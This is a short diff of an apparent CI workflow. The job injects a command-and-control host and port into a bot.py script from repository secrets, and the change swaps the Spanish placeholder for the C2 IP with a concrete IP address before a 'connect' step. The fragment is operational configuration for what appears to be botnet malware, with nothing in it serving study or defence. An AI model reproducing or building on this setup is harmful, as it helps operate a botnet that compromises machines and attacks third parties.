@@ -24,7 +24,7 @@ jobs:
           C2_HOST: ${{ secrets.C2_HOST }}
           C2_PORT: ${{ secrets.C2_PORT }}
         run: |
-          sed -i "s|TU_IP_DEL_CNC|$C2_HOST|" bot.py
+          sed -i "s|143.20.99.154|$C2_HOST|" bot.py
           sed -i "s|^C2_PORT.*|C2_PORT = $C2_PORT|" bot.py
           grep -E "^C2_HOST|^C2_PORT" bot.py
       - name: connect
